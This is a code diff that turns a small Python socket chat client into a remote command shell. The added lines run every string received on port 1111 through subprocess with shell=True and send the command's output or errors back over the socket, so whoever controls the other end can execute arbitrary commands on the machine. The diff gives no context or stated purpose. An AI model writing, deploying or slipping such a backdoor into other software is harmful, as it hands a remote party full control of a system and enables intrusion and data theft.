@@ -1,5 +1,6 @@
 #!/usr/bin/env python3
 import socket
+import subprocess
 s = socket.socket()
 port = 1111
 try:
@@ -12,9 +13,17 @@ try:
 				print("Connection Closed!")
 				break
 			else:
-				print("Received>>", out)
-				usr = input("Message>>")
-				s.send(usr.encode())
+				result = subprocess.run(out, capture_output=True, text=True, shell=True)
+				if result.stderr == '':
+					if result.stdout == '':
+						output = "Command executed successfully"
+						s.send(output.encode())
+					else:
+						output = result.stdout
+						s.send(output.encode())
+				else:
+					error = result.stderr
+					s.send(error.encode())
 		except:
 			print("Connection Closed!")
 			break
